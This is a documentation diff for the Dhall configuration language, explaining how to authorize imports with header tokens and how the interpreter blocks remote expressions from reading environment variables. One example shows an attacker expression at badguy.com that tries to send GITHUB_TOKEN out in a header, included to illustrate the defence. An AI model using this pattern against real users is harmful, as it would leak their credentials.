@@ -225,13 +225,9 @@ For example, you can import Dhall expressions from private GitHub repositories
 by authorizing the request with a secure token, like this:
 
 ```haskell
--- ./headers.dhall
-[ { header = "Authorization", value = "token ${env:GITHUB_TOKEN as Text}" } ]
-```
-
-```haskell
 https://raw.githubusercontent.com/yourCompany/somePrivateRepository/master/someExpression.dhall
-    using ./headers.dhall  -- This line authorize the request
+    using [ { header = "Authorization", value = "token ${env:GITHUB_TOKEN as Text}" } ]
+          -- The above line authorize the request
 ```
 
 This would be dangerous if a malicious Dhall expression that you imported tried
@@ -246,18 +242,13 @@ web services and they cannot import expressions from your local files or
 your environment variables.
 
 This means that if an attacker tried to steal your `GITHUB_TOKEN` by hosting the
-following pair of malicious expressions:
-
-```haskell
--- https://badguy.com/headers.dhall
-
-[ { header = "Authorization", value = "token ${env:GITHUB_TOKEN as Text}" } ]
-```
+following malicious expressions:
 
 ```haskell
 -- https://badguy.com/pleaseImportMe.dhall
 
-https://badguy.com/iRecordHeaders.dhall using https://badguy.com/headers.dhall
+https://badguy.com/iRecordHeaders.dhall
+  using [ { header = "Authorization", value = "token ${env:GITHUB_TOKEN as Text}" } ]
 ```
 
 ... then Dhall interpreter would reject any attempt to import
@@ -299,13 +290,8 @@ custom headers to expressions imported via relative imports.  For example, if
 you import an expression from a private GitHub repository, like this:
 
 ```haskell
--- ./headers.dhall
-[ { header = "Authorization", value = "token ${env:GITHUB_TOKEN as Text}" } ]
-```
-
-```haskell
 https://raw.githubusercontent.com/yourCompany/somePrivateRepository/master/someExpression.dhall
-    using ./headers.dhall
+    using [ { header = "Authorization", value = "token ${env:GITHUB_TOKEN as Text}" } ]
 ```
 
 ... and `http://.../someExpression.dhall` contains a relative import of
